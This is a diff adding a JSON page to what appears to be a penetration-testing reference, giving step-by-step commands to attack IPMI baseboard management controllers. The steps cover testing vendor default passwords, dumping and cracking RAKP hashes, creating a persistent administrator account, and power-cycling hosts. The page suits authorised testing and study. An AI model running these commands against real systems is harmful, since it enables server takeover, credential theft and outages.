@@ -1,0 +1,368 @@
+{
+ "slug": "ipmi",
+ "title": "IPMI — Complete Command Reference",
+ "navTitle": "",
+ "icon": "🔧",
+ "sector": "network",
+ "group": "network",
+ "groupLabel": "Network Services",
+ "kind": "service",
+ "order": 110,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "ipmi"
+ ],
+ "description": "IPMI is a management interface that sits below the operating system. A reachable BMC with a default credential can give you power control, console access, and sometimes a direct path to the host — even when the OS itself is fully patched. It is UDP, so a TCP-only pivot cannot reach it.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "ipmi-detect-ipmi",
+   "title": "Detect IPMI",
+   "rawTitle": "Detect IPMI",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "ipmi-01",
+     "n": "01",
+     "title": "Probe the BMC on UDP 623",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "sudo nmap -sU -p623 --script ipmi-version <TARGET_IP>\nsudo nmap -sU -p623 -sV <TARGET_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`623/udp open` and an `IPMI version` string in the script output.",
+      "decision": "open and reporting IPMI 2.0 → Step 02. `open|filtered` → resend the query from the pivot; UDP scans are unreliable.",
+      "next": "Step 02.",
+      "mistake": "scanning UDP through a SOCKS proxy. SOCKS carries TCP only; run this from the pivot itself.",
+      "evidence": "the nmap UDP result and the reported BMC version."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ipmi",
+     "tags": [
+      "ipmi"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ipmi-anonymous-access",
+   "title": "Anonymous access",
+   "rawTitle": "Anonymous access",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "ipmi-02",
+     "n": "02",
+     "title": "Test default credentials",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "ipmitool -I lanplus -H <TARGET_IP> -U ADMIN -P ADMIN chassis status\nipmitool -I lanplus -H <TARGET_IP> -U root -P calvin chassis status\nipmitool -I lanplus -H <TARGET_IP> -U admin -P password user list"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "`ipmitool` is not installed on the audit host (`sudo apt install ipmitool`). The nmap probe needs no extra tooling.",
+      "lookFor": "a chassis status response, or a `user list` showing accounts and privilege levels.",
+      "decision": "a default pair works → Step 03. All rejected → try vendor defaults, or capture the RAKP hash in Step 04.",
+      "next": "Step 03 or Step 04.",
+      "mistake": "using `-I lan` instead of `-I lanplus`. IPMI 2.0 needs `lanplus`; the old `lan` interface fails against most BMCs.",
+      "evidence": "the credential that worked and the account list it returned."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ipmi",
+     "tags": [
+      "ipmi"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "ipmi-03",
+     "n": "03",
+     "title": "Enumerate the BMC",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "ipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' user list\nipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' chassis status\nipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' fru print\nipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' sel list\nipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' lan print 1"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "a working IPMI credential from Step 02.",
+      "lookFor": "other accounts and their privilege levels, the hardware model, event-log entries, and the BMC network configuration.",
+      "decision": "an administrator-level account exists → Step 05 (add a user or change a password). Read-only access → use `fru` and `sel` for host detail and move on.",
+      "next": "Step 05.",
+      "mistake": "assuming an account with `USER` privilege can do everything. User-level IPMI cannot change power state or accounts.",
+      "evidence": "the user list with privilege levels, plus the FRU and LAN output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ipmi",
+     "tags": [
+      "ipmi"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ipmi-exploit",
+   "title": "Exploit",
+   "rawTitle": "Exploit",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "ipmi-04",
+     "n": "04",
+     "title": "Capture a RAKP hash",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "msfconsole -q -x 'use auxiliary/scanner/ipmi/ipmi_dumphashes; set RHOSTS <TARGET_IP>; run; exit'\nhashcat -m 7300 <HASH_FILE> <WORDLIST>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "the BMC answers IPMI 2.0 and you have no working credential. The capture tool is not part of the default install.",
+      "lookFor": "a RAKP response hash for a valid username, then a cracked plaintext.",
+      "decision": "hash captured → crack it and return to Step 02. No hash for any name → the BMC may require IPMI 1.5 or a different transport.",
+      "next": "Step 02 with the recovered credential.",
+      "mistake": "submitting the full RAKP message to hashcat. Extract only the hash fields in the format `-m 7300` expects.",
+      "evidence": "the captured hash (redacted) and the cracked credential."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ipmi",
+     "tags": [
+      "ipmi"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "ipmi-05",
+     "n": "05",
+     "title": "Create an account or reset one",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "ipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' user set name 3 oscp\nipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' user set password 3 '<NEW_PASSWORD>'\nipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' user priv 3 4\nipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' user enable 3\nipmitool -I lanplus -H <TARGET_IP> -U oscp -P '<NEW_PASSWORD>' chassis status"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "an administrator-level IPMI credential. This changes target state; confirm scope first.",
+      "lookFor": "a new account that authenticates at administrator privilege.",
+      "decision": "the account works → you now hold persistent BMC access. Denied → the account you have is not administrator level.",
+      "next": "Step 06.",
+      "mistake": "leaving the new account behind. Remove it at the end of the engagement.",
+      "evidence": "the account id, the commands used, and the successful login."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ipmi",
+     "tags": [
+      "ipmi"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "ipmi-06",
+     "n": "06",
+     "title": "Power control and console",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "ipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' chassis power status\nipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' chassis power cycle\nipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' sol activate"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "administrator-level IPMI access, and an explicit decision that a reboot is acceptable.",
+      "lookFor": "the current power state, a successful cycle, and a serial console.",
+      "decision": "console access works → you can watch boot and interact with the loader. A power cycle is destructive → get approval before running it.",
+      "next": "proof capture, then restore power state.",
+      "mistake": "power-cycling a production host. This is the most destructive action on the page; it needs explicit authorisation.",
+      "evidence": "the power status before and after, and the console transcript."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ipmi",
+     "tags": [
+      "ipmi"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ipmi-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Finding",
+      "Do this",
+      "Do not"
+     ],
+     "rows": [
+      [
+       "623/udp open",
+       "Test defaults (Step 02)",
+       "Scan UDP through SOCKS"
+      ],
+      [
+       "Default credential works",
+       "Enumerate users (Step 03)",
+       "Stop at `chassis status`"
+      ],
+      [
+       "No credential",
+       "Capture a RAKP hash (Step 04)",
+       "Brute-force the BMC login blindly"
+      ],
+      [
+       "Admin access",
+       "Add an account (Step 05)",
+       "Leave it behind afterwards"
+      ],
+      [
+       "Console needed",
+       "`sol activate` (Step 06)",
+       "Power-cycle without approval"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ipmi-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "`Unable to establish IPMI v2 / RMCP+ session`",
+       "Wrong interface or cipher",
+       "Use `-I lanplus`; add `-C 3` for older BMCs"
+      ],
+      [
+       "`RAKP 2 message indicates an error`",
+       "Wrong password",
+       "Confirm the account and privilege level"
+      ],
+      [
+       "`Activate failed: Invalid Session ID`",
+       "Stale session",
+       "Reconnect; the BMC limits concurrent sessions"
+      ],
+      [
+       "UDP scan finds nothing",
+       "Filtered or wrong subnet",
+       "Probe from the pivot on the same segment"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ipmi-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The BMC version and the open UDP port.",
+      "The account and privilege level that authenticated.",
+      "The FRU/hardware detail and the LAN configuration.",
+      "For the hash path: the captured hash (redacted) and the cracked credential.",
+      "Any change to accounts or power state, with the restore action."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ipmi-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`man ipmitool`.",
+      "HackTricks, IPMI pentesting:"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ipmi-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands were adapted from the private lotus-vault field notes and from the previous `other-services` page. `ipmitool` is not installed on the audit host, so every `ipmitool` step is **Documented** and marked as environment dependent. No BMC was contacted. All state-changing steps are **Advanced** and must only run on an authorised lab target."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 6,
+ "commandCount": 6
+}
